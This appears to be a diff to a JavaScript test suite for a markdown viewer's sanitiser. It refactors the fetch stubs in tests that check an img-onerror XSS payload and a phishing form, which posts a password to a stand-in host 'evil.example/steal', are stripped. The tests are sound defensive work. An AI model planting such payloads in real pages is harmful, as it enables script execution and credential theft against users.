@@ -13,6 +13,12 @@ import { renderMarkdownInto } from "../../lib/viewer.js";
 describe("renderMarkdownInto", () => {
   let body;
 
+  const okResponse = (text) => ({
+    ok: true,
+    headers: { get: () => null },
+    text: async () => text,
+  });
+
   beforeEach(() => {
     body = document.createElement("div");
     document.body.appendChild(body);
@@ -29,7 +35,7 @@ describe("renderMarkdownInto", () => {
   it("strips an <img onerror> that marked passed through as raw HTML", async () => {
     const malicious = '<h1>hi</h1>\n<img src="x" onerror="window.pwned = true">';
     window.marked = { parse: () => malicious };
-    vi.stubGlobal("fetch", vi.fn(async () => ({ text: async () => "irrelevant, marked is stubbed" })));
+    vi.stubGlobal("fetch", vi.fn(async () => okResponse("irrelevant, marked is stubbed")));
 
     await renderMarkdownInto("/x.md", body);
 
@@ -41,7 +47,7 @@ describe("renderMarkdownInto", () => {
 
   it("strips a <form> phishing injection", async () => {
     window.marked = { parse: () => '<p>Notice</p><form action="https://evil.example/steal"><input name="password"></form>' };
-    vi.stubGlobal("fetch", vi.fn(async () => ({ text: async () => "irrelevant" })));
+    vi.stubGlobal("fetch", vi.fn(async () => okResponse("irrelevant")));
 
     await renderMarkdownInto("/x.md", body);
 
@@ -53,7 +59,7 @@ describe("renderMarkdownInto", () => {
   it("falls back to plain text (never renders raw HTML) when DOMPurify failed to load", async () => {
     delete window.DOMPurify;
     window.marked = { parse: () => '<img src="x" onerror="window.pwned = true">' };
-    vi.stubGlobal("fetch", vi.fn(async () => ({ text: async () => "source text" })));
+    vi.stubGlobal("fetch", vi.fn(async () => okResponse("source text")));
 
     await renderMarkdownInto("/x.md", body);
 
